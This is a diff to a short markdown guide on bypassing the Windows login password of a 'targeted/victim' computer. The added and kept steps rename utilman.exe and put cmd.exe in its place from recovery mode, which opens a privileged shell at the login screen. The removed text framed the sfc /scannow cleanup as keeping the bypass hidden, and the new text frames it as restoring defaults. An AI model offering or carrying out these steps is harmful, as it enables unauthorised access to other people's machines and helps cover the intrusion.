@@ -13,10 +13,11 @@
 # BYPASSING PASSWORD AT THE USER ENTRY LEVEL
 If you want to gain targeted/victim access to the computer or any other system, try undergoing the following steps;
 1. Go to advanced options ---> Select cmd
-2. Execute command ren utilman.exe utilman_backup.exe
-3. Execute command ren cmd.exe utilman.exe
-4. Select continue
+2. The default X: drive will be chosen. Change the directory to C:
+3. Execute command ren utilman.exe utilman_backup.exe
+4. Execute command ren cmd.exe utilman.exe
+5. Select continue
 
-If you want to make sure the bypass activity stays hidden;
+Now, to make sure every system becomes normal as default;
 1. Run Windows Powershell as administrator
 2. Execute command sfc /scannow.
